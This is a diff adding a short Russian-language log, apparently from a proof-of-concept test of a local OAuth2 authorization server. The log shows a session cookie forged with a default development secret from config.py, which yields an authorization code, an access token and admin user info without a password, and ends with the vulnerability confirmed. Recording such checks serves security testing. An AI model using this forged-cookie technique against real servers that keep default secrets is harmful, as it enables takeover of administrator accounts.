@@ -1,0 +1,11 @@
+[+] Authorization Server запущен: http://127.0.0.1:55397 (AUTH_SESSION_SECRET не задан)
+[1] GET /oauth2/authorize без cookie          -> HTTP 200, форма входа (пользователь не аутентифицирован)
+[2] Cookie auth_session подписана секретом из config.py: dev-only-session-secret-chan...
+[3] GET /oauth2/authorize с подделанной cookie -> HTTP 302
+    Location: https://oauth.pstmn.io/v1/callback?code=<43 симв.>&state=... — код авторизации ВЫДАН без пароля
+[4] POST /oauth2/token (code + code_verifier)  -> HTTP 200
+    access_token получен (738 симв.)
+[5] GET /userinfo с полученным токеном          -> HTTP 200
+    {"sub": "admin", "name": "Администратор системы", "preferred_username": "admin", "email": "admin@university.local", "roles": ["ADMIN"]}
+
+ИТОГ: УЯЗВИМОСТЬ ПОДТВЕРЖДЕНА — выполнен обход входа под учётной записью admin без пароля.
